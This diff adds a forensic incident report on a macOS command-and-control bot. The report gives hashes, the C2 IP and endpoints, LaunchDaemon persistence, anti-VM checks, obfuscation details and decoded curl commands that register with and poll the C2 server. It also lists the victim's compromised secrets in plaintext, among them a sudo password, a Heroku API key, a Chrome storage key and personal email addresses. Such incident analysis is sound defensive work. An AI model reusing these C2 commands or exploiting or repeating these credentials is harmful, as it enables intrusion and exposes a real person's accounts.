@@ -1,0 +1,98 @@
+=== MALWARE INCIDENT REPORT ===
+Date discovered: 2026-06-14
+Date installed: 2025-08-12 09:07:54 MSK
+Duration of compromise: ~10 months
+
+=== MALWARE TYPE ===
+macOS C2 bot with arbitrary command execution
+Custom base64 obfuscation, anti-VM checks
+
+=== HASHES ===
+SHA256 (helper binary): f319481ebbd544f92d198e0918d4e3de7157dcfa2174643db0707f30fbc5c344
+CDHash: eda8aa4a03957192b1285f4f89fc26208d91c93a
+Signature: adhoc, linker-signed
+Identifier: app
+Format: Mach-O universal (x86_64 + arm64)
+SDK: 15.9.0 (macOS Sequoia)
+
+=== C2 INFRASTRUCTURE ===
+IP: 45.94.47.149
+Endpoints:
+  - POST /api/join/ (registration)
+  - GET  /api/tasks/{bot_id} (command polling)
+Poll interval: 60 seconds
+
+=== BOT IDENTITY ===
+Bot ID: yOMa2fwupWM266zdYJpLxA==
+Username hash: mSRveleQPAJZejW6pisE53RcG86iUM8UxF23UHt4cJM=
+
+=== PERSISTENCE ===
+LaunchDaemon: /Library/LaunchDaemons/com.finder.helper.plist
+  Label: com.finder.helper
+  RunAtLoad: true, KeepAlive: true
+  ProgramArguments: ["/bin/bash", "/Users/andrei/.agent"]
+  Owner: root:wheel
+
+Agent script: /Users/andrei/.agent
+  Polls /dev/console every 1s for logged-in user
+  Runs: sudo -u {user} /Users/andrei/.helper
+
+=== ANTI-VM CHECKS ===
+- SPMemoryDataType: QEMU, VMware, KVM
+- SPHardwareDataType serials: Z31FHXYQ0J, C07T508TG1J2, C02TM2ZBHX87
+- Chip: Unknown
+- Intel Core 2
+
+=== OBFUSCATION ===
+Triple-layer: XOR arrays → hex encoding → custom base64
+Custom base64 alphabet: )_CFjlzuXZVP5!+Np-26dw$KGeTQn=A31E0DS9*kYB8&m?Ov(>c%#xrIgLhyMbfW
+
+=== DECODED STRINGS ===
+- curl -s -X POST http://45.94.47.149/api/join/ -d '
+- curl -s 'http://45.94.47.149/api/tasks/
+- /tmp/.botlock
+- /.username
+- /.id
+- /.helper
+- rm -f 
+- repeat;
+- execute;
+- pong
+
+=== C2 COMMANDS ===
+- execute;{cmd} — run via system()
+- repeat; — re-poll
+- pong — heartbeat
+- delete — self-destruct (rm -f)
+
+=== FILES ON DISK ===
+/Library/LaunchDaemons/com.finder.helper.plist  (root:wheel, deleted)
+/Users/andrei/.agent    (andrei:staff, 294 bytes)
+/Users/andrei/.helper   (andrei:staff, 173360 bytes)
+/Users/andrei/.id       (andrei:staff, 24 bytes)
+/Users/andrei/.username (andrei:staff, 44 bytes)
+/tmp/.botlock           (created at runtime, cleaned by atexit)
+
+=== COMPROMISED CREDENTIALS ===
+- SSH private key: ~/.ssh/id_rsa
+- Sudo password: ~/.pass (plaintext "ninth")
+- Heroku API: ~/.netrc (lijid88497@iucake.com / deebfe90-7bca-4eb7-a969-6d00004baed5)
+- HuggingFace token: ~/.cache/huggingface/token
+- ProjectDiscovery API: ~/.pdcp/credentials.yaml (ilya.andreev.and@gmail.com)
+- GitHub CLI: ~/.config/gh/hosts.yml (andrd3v)
+- Chrome Safe Storage AES key: oVewaLXwRn+YahF8UEx/fw== (decrypts all Chrome passwords/cookies)
+- Keychain: GitHub token, Yandex (lolopolo45@yandex.ru), Ledger BT keys
+
+=== ACCESSIBLE DATA (no TCC prompt needed) ===
+- Chrome cookies (3081): Google, GitHub, Apple, VK, Yandex, Sberbank, Tinkoff, Telegram
+- iMessage: ~/Library/Messages/chat.db
+- Apple Notes: NoteStore.sqlite
+- Contacts: AddressBook (7 sources)
+- Mail: ~/Library/Mail/
+- Safari: History.db, Bookmarks.plist
+- Clipboard: via osascript
+- Screenshots: via screencapture
+
+=== INSTALLATION VECTOR ===
+Unknown. No quarantine xattr, no pkg receipts, zsh history starts Nov 2025.
+Plist owned root:wheel — required root access to install.
